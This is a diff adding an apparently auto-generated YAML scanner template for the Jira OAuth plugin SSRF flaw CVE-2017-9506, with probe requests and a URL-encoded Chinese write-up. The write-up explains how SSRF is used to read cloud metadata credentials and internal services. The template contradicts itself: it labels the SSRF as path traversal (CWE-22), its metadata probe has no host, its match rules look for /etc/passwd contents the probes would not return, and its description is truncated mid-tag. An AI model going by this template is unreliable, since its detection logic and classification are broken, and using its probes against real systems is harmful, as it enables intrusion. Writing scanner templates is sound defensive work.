@@ -1,0 +1,120 @@
+Id:
+VulnIde: 'vuln-Tss-5331'
+Name: 'CVE-2017-9506-Atlassian Jira OAuth Plugin SSRF漏洞'
+CVEId: 'CVE-2017-9506'
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '//plugins/servlet/oauth/users/icon-uri?consumerUri=http://www.google.co.uk'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+  - Method: GET
+    Url: '/latest/meta-data/'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64)
+    Remark: '语料中的漏洞链接（已归一化为路径）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -100
+    Target: body
+    Condition: contains_any
+    Content: |-
+      root:x:0:0:root:
+      root:!:0:0:
+      root:*:0:0:
+      daemon:x:1:1
+      [boot loader]
+      [extensions]
+      ; for 16-bit app support
+      WINDOWS=
+      /etc/passwd
+TestDepth: single-domain
+Verification: unverified
+Confidence: 50
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】CVE-2017-9506-Atlassian Jira OAuth Plugin SSRF漏洞
+  
+  【复现要点（语料节选）】
+  %3Ch2%3E概念验证%3C/h2%3E
+  %3Cp%3ESSRF和XSS%3C/p%3E
+  %3Cpre class="brush:bash;toolbar:false"%3Ehttps://jira.you.com//plugins/servlet/oauth/users/icon-uri?consumerUri=http://www.google.co.uk
+  %3C/pre%3E
+  %3Ch2%3ECVE-2017 -9506%3C/h2%3E
+  %3Cp%3EAtlassian OAuth插件1.3.0版本1.9.12之前和2.0.0版本2.0.4之前的IconUriServlet允许远程攻击者访问内部网络资源的内容和/或通过服务器端请求伪造（SSRF）执行XSS攻击。%3C/p%3E
+  %3Cp%3E根据Atlassian Jira的说法，以下版本容易受到攻击：%3C/p%3E
+  %3Cul%3E
+  %3Cli%3E吉拉< 7.3.5%3C/li%3E
+  %3C/ul%3E
+  %3Ch2%3ESSRF概述%3C/h2%3E
+  %3Cp%3E在服务器端请求伪造（SSRF）攻击中，攻击者可以滥用服务器上的功能来读取或更新内部资源。攻击者可以提供或修改服务器上运行的代码将读取或提交数据的URL，并且通过仔细选择URL，攻击者可能能够读取服务器配置（例如AWS元数据）、连接到内部服务（例如启用http的数据库）或对内部服务执行发布请求。不打算暴露。%3C/p%3E
+  %3Ch2%3E描述%3C/h2%3E
+  %3Cp%3E目标应用程序可能具有从URL导入数据、将数据发布到URL或以其他方式从可被篡改的URL读取数据的功能。攻击者通过提供完全不同的URL或操纵URL的构建方式（路径穿越等）来修改对此功能的调用。%3C/p%3E
+  %3Cp%3E当操纵的请求发送到服务器时，服务器端代码拾取操纵的URL并尝试将数据读取到操纵的URL。通过选择目标URL，攻击者可能能够从未直接暴露在互联网上的服务中读取数据：%3C/p%3E
+  %3Cp%3E云服务器元数据-AWS等云服务在http://169.254.169.254/latest/meta-data/上提供了一个REST接口，可以在其中提取重要的配置，有时甚至是验证密钥%3C/p%3E
+  %3Cp%3E数据库HTTP接口-MongoDB等NoSQL数据库在HTTP端口上提供REST接口。%3Cbr%3E
+  Docker和Kubetnetes -如果本地端口在内部暴露，攻击者可以创建/删除Pod和容器并检索其他秘密。%3C/p%3E
+  %3Cp%3E如果数据库预计仅对内部可用，则可能会禁用身份验证，攻击者可以提取数据%3Cbr%3E
+  内部REST界面%3C/p%3E
+  %3Cp%3E文件-攻击者可能能够使用file：//URIs读取文件%3Cbr
+  
+  【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+  【语料来源】xsssql（xsssql/aid-8914）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=108914
+  https://github.com/labsbots/CVE-2017-9506
+PocType: yaml
+PocNum: 2
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: CVE-2017-9506-Atlassian Jira OAuth Plugin SSRF漏洞
+    Description: |
+      【语料描述】CVE-2017-9506-Atlassian Jira OAuth Plugin SSRF漏洞
+      
+      【复现要点（语料节选）】
+      %3Ch2%3E概念验证%3C/h2%3E
+      %3Cp%3ESSRF和XSS%3C/p%3E
+      %3Cpre class="brush:bash;toolbar:false"%3Ehttps://jira.you.com//plugins/servlet/oauth/users/icon-uri?consumerUri=http://www.google.co.uk
+      %3C/pre%3E
+      %3Ch2%3ECVE-2017 -9506%3C/h2%3E
+      %3Cp%3EAtlassian OAuth插件1.3.0版本1.9.12之前和2.0.0版本2.0.4之前的IconUriServlet允许远程攻击者访问内部网络资源的内容和/或通过服务器端请求伪造（SSRF）执行XSS攻击。%3C/p%3E
+      %3Cp%3E根据Atlassian Jira的说法，以下版本容易受到攻击：%3C/p%3E
+      %3Cul%3E
+      %3Cli%3E吉拉< 7.3.5%3C/li%3E
+      %3C/ul%3E
+      %3Ch2%3ESSRF概述%3C/h2%3E
+      %3Cp%3E在服务器端请求伪造（SSRF）攻击中，攻击者可以滥用服务器上的功能来读取或更新内部资源。攻击者可以提供或修改服务器上运行的代码将读取或提交数据的URL，并且通过仔细选择URL，攻击者可能能够读取服务器配置（例如AWS元数据）、连接到内部服务（例如启用http的数据库）或对内部服务执行发布请求。不打算暴露。%3C/p%3E
+      %3Ch2%3E描述%3C/h2%3E
+      %3Cp%3E目标应用程序可能具有从URL导入数据、将数据发布到URL或以其他方式从可被篡改的URL读取数据的功能。攻击者通过提供完全不同的URL或操纵URL的构建方式（路径穿越等）来修改对此功能的调用。%3C/p%3E
+      %3Cp%3E当操纵的请求发送到服务器时，服务器端代码拾取操纵的URL并尝试将数据读取到操纵的URL。通过选择目标URL，攻击者可能能够从未直接暴露在互联网上的服务中读取数据：%3C/p%3E
+      %3Cp%3E云服务器元数据-AWS等云服务在http://169.254.169.254/latest/meta-data/上提供了一个REST接口，可以在其中提取重要的配置，有时甚至是验证密钥%3C/p%3E
+      %3Cp%3E数据库HTTP接口-MongoDB等NoSQL数据库在HTTP端口上提供REST接口。%3Cbr%3E
+      Docker和Kubetnetes -如果本地端口在内部暴露，攻击者可以创建/删除Pod和容器并检索其他秘密。%3C/p%3E
+      %3Cp%3E如果数据库预计仅对内部可用，则可能会禁用身份验证，攻击者可以提取数据%3Cbr%3E
+      内部REST界面%3C/p%3E
+      %3Cp%3E文件-攻击者可能能够使用file：//URIs读取文件%3Cbr
+      
+      【判定依据】读取目标敏感文件成功，响应体出现 passwd 类文件内容特征即判定。
+      【语料来源】xsssql（xsssql/aid-8914）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: Arbitrary File Read / Path Traversal (xsssql aid-8914)
+    Description: |
+      [Corpus] Arbitrary File Read / Path Traversal in the component described by the article (aid-8914). Probe request(s) are normalized from the original PoC in the corpus; a match indicates the vulnerability pattern is reproducible on the target. See the Chinese block for the full corpus excerpt and source.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
